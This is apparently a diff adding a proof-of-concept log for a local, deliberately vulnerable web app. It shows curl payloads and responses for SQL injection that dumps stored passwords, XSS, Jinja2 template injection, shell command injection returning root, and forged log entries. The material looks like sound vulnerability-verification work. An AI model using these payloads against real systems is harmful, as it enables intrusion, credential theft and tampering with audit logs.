@@ -1,0 +1,37 @@
+=== V1 (CWE-89) ===
+$ curl -s "http://127.0.0.1:18080/user/'%20OR%20'1'='1"
+HTTP/1.1 200 OK
+[!] SQL-ін'єкція (CWE-89): витік усіх записів таблиці test:
+{"data":"[('test', 'test'), ('erlik', '$x&3de)GwWEIjyhpsA'), ('erlik', '12345'), ('erlik', 'f2Vbhj38qrS4018JDS
+
+=== V2 (CWE-79) ===
+$ curl -s "http://127.0.0.1:18080/welcome2/<img src=x onerror=alert(1)>"
+HTTP/1.1 200 OK
+[!] Неекранований HTML/XSS у відповіді (CWE-79):
+Welcome <img src=x onerror=alert(1)>
+
+=== V3 (CWE-1336 / CWE-79) ===
+$ curl -s -G --data-urlencode "name={{7*7}}<script>alert(1)</script>" http://127.0.0.1:18080/hello
+HTTP/1.1 200 OK
+[!] Виконання виразу Jinja2 {{7*7}} -> 49 та XSS (CWE-1336 / CWE-79):
+<div> <h1>Hello</h1> 49<script>alert(1)</script> </div>
+
+=== V4 (CWE-78) ===
+$ curl -s "http://127.0.0.1:18080/get_users?hostname=127.0.0.1;id"
+HTTP/1.1 200 OK
+[!] Ін'єкція команд ОС через shell=True (CWE-78):
+uid=0(root) gid=0(root) groups=0(root)
+
+=== V5 (CWE-78) ===
+$ curl -s "http://127.0.0.1:18080/run_file?filename=;id"
+HTTP/1.1 200 OK
+[!] Ін'єкція команд ОС у /bin/bash через shell=True (CWE-78):
+uid=0(root) gid=0(root) groups=0(root)
+
+=== V6 (CWE-117) ===
+$ curl -s "http://127.0.0.1:18080/logs?data=ok%0AINFO:root:FAKE_ADMIN_LOGIN" && curl -s http://127.0.0.1:18080/get_log/
+HTTP/1.1 200 OK
+[!] Підроблений запис у restapi.log (CWE-117):
+INFO:root:FAKE_ADMIN_LOGIN
+INFO:werkzeug:172.21.0.1 - - [16/Dec/2026 20:55:48] "GET /logs?data=ok%0AINFO:root:FAKE_ADMIN_LOGIN HTTP/1.1" 200 -
+
